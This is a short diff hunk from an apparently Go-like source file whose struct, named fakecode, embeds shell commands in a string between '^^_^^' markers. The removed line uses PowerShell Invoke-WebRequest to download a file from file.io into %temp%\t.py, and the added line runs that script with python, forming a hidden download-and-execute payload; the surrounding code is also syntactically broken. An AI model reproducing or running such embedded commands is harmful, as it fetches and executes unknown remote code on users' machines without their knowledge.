@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/V1Dx3j -OutFile %temp%\t.py`^^_^^"  
+    string +="^^_^^`exec`cd %temp% && python t.py`^^_^^"  
 
 
 
